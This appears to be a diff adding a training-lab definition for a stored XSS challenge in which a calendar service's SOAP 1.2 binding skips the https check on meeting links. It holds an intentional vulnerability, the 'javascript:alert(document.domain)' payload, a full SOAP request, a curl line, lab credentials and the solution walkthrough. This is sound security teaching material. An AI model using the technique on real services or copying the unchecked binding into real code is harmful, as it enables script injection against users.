@@ -1,0 +1,166 @@
+id: soap12-meeting-link
+order: 44
+title: "javascript: meeting links through the SOAP 1.2 binding"
+category: soap-api
+technique: context
+api: soap
+api_entry:
+  type: SOAP API
+  endpoint: /soap/CalendarSync
+  docs: /soap/CalendarSync?wsdl
+difficulty: intermediate
+summary: CalendarSync checks meeting links on one of its two bindings. The Calendar's Join buttons use them as links.
+description: |
+  Every event on the **Calendar** can have a **Join** link to its online meeting, and invitations appear in the
+  invitee's *Invitations* list. CalendarSync only accepts `https://` meeting links — or so the desktop connectors
+  find. The WSDL describes a second binding, used by the meeting-room panels.
+
+  Invite **Priya Shah** to a meeting; she joins it from her Invitations. Make script run when she does.
+application:
+  feature: Calendar — Join links and invitations
+  route: /calendar
+  method: POST /soap/CalendarSync PublishEvent over SOAP 1.2 (store) → GET /calendar (render) → click Join
+vulnerable_input:
+  source: SOAP 1.2 request body, PublishEvent/Event
+  name: MeetingUrl
+output_context: URL in an href attribute (HTML-encoded, scheme not checked)
+sink: meetingHref() in routes/calendar.js → <a class="join" href="<%= e.href %>">
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-83
+      name: Improper Neutralization of Script in Attributes in a Web Page
+learning_objectives:
+  - Find the second binding of a SOAP service in its WSDL and call it (SOAP 1.2 envelope namespace, application/soap+xml with action=).
+  - Check that every binding of a service runs the same validation.
+  - Understand that attribute encoding does not make a URL safe; the scheme decides.
+prerequisites:
+  - Completed "Stored XSS in a calendar event published over SOAP".
+  - Completed "Case-sensitive URL scheme filter on the profile website".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens on /calendar when Priya selects Join on her newest invitation.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/calendar$
+  victim_steps:
+    - login: victim
+    - goto: /calendar
+    - click: '#invitations .invitation a.join'
+    - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset soap12-meeting-link). Published events are removed.
+  control_api: 'POST /control/activate {"labId": "soap12-meeting-link", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/soap/calendar.js
+    - services/app/src/routes/calendar.js
+  region: lab:soap12-meeting-link
+  vulnerable: The SOAP 1.2 binding stores MeetingUrl without the https check the 1.1 binding runs; the Calendar writes it into href, encoded for the attribute only.
+  secure: Both bindings require an absolute https URL, and the Calendar checks the scheme again before writing a Join link.
+  secure_reference: services/app/src/soap/calendar.js and services/app/src/routes/calendar.js (#region lab:soap12-meeting-link, secure branches)
+  data_flow:
+    - 'Source: POST /soap/CalendarSync, Content-Type application/soap+xml (SOAP 1.2), Event/MeetingUrl'
+    - 'Validation skipped: meetingUrlFor(value, binding) checks the scheme only when binding.version is 1.1'
+    - 'Storage: calendar_events.meeting_url, Priya in event_attendees'
+    - 'Sink: <a class="btn btn-primary btn-sm join" href="javascript:alert(document.domain)">Join</a> in Priya''s Invitations'
+  root_cause: >-
+    Validation lived in one binding's code path. A second binding of the same operation was added without it,
+    and the page trusted the service instead of checking the URL scheme where it builds the link.
+  remediation: >-
+    Validate in the operation, shared by every binding and transport; and allow only http(s) URLs in href at
+    output.
+hints:
+  - Publish an event with a javascript: meeting link. What does the fault say?
+  - The WSDL has two bindings and two ports. What changes between a SOAP 1.1 and a SOAP 1.2 request?
+  - Priya only clicks Join on her newest invitation, so invite her.
+solution:
+  payload: 'javascript:alert(document.domain)'
+  walkthrough: |
+    1. Over SOAP 1.1 (`text/xml` + `SOAPAction`), `MeetingUrl` `javascript:alert(document.domain)` is refused:
+       "MeetingUrl must be an absolute https:// URL."
+    2. The WSDL also has `CalendarSyncSoap12`. Send the same event over SOAP 1.2 — the envelope namespace is
+       `http://www.w3.org/2003/05/soap-envelope`, the action moves into the Content-Type — and invite Priya:
+       ```http
+       POST /soap/CalendarSync HTTP/1.1
+       Host: localhost:8280
+       Content-Type: application/soap+xml; charset=utf-8; action="urn:halcyon-logistics:calendar-sync:v2/PublishEvent"
+
+       <?xml version="1.0" encoding="utf-8"?>
+       <soap12:Envelope xmlns:soap12="http://www.w3.org/2003/05/soap-envelope">
+         <soap12:Header>
+           <wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+             <wsse:UsernameToken>
+               <wsse:Username>alex.rivera</wsse:Username>
+               <wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password>
+             </wsse:UsernameToken>
+           </wsse:Security>
+         </soap12:Header>
+         <soap12:Body>
+           <PublishEvent xmlns="urn:halcyon-logistics:calendar-sync:v2">
+             <Event>
+               <Uid>room-panel-2.14-0930</Uid>
+               <Subject>Carrier onboarding sync</Subject>
+               <StartsAt>2026-12-17T09:30:00Z</StartsAt>
+               <EndsAt>2026-12-17T10:00:00Z</EndsAt>
+               <Location>Room 2.14</Location>
+               <MeetingUrl>javascript:alert(document.domain)</MeetingUrl>
+               <Attendees>
+                 <Attendee>priya.shah</Attendee>
+               </Attendees>
+             </Event>
+           </PublishEvent>
+         </soap12:Body>
+       </soap12:Envelope>
+       ```
+       Send it from **Developers → API console** (method POST, the path, the headers and the body), or save the body to a file and use `curl -X POST http://localhost:8280/soap/CalendarSync -H "Content-Type: …" -H "SOAPAction: …" --data-binary @body.xml`.
+    3. The event is stored. On the Calendar its Join link is `href="javascript:alert(document.domain)"`.
+    4. Run the victim simulation: Priya opens the Calendar and selects Join on your invitation.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /developers/console
+    - select:
+        selector: '#console-method'
+        value: POST
+    - fill:
+        selector: '#console-url'
+        value: /soap/CalendarSync
+    - fill:
+        selector: '#console-headers'
+        value: |-
+          Content-Type: application/soap+xml; charset=utf-8; action="urn:halcyon-logistics:calendar-sync:v2/PublishEvent"
+    - fill:
+        selector: '#console-body'
+        value: |-
+          <?xml version="1.0" encoding="utf-8"?>
+          <soap12:Envelope xmlns:soap12="http://www.w3.org/2003/05/soap-envelope">
+            <soap12:Header>
+              <wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+                <wsse:UsernameToken>
+                  <wsse:Username>alex.rivera</wsse:Username>
+                  <wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password>
+                </wsse:UsernameToken>
+              </wsse:Security>
+            </soap12:Header>
+            <soap12:Body>
+              <PublishEvent xmlns="urn:halcyon-logistics:calendar-sync:v2">
+                <Event>
+                  <Uid>room-panel-2.14-0930</Uid>
+                  <Subject>Carrier onboarding sync</Subject>
+                  <StartsAt>2026-12-17T09:30:00Z</StartsAt>
+                  <EndsAt>2026-12-17T10:00:00Z</EndsAt>
+                  <Location>Room 2.14</Location>
+                  <MeetingUrl>javascript:alert(document.domain)</MeetingUrl>
+                  <Attendees>
+                    <Attendee>priya.shah</Attendee>
+                  </Attendees>
+                </Event>
+              </PublishEvent>
+            </soap12:Body>
+          </soap12:Envelope>
+    - click: '#console-send'
+    - waitFor: '#console-response[data-done="1"]'
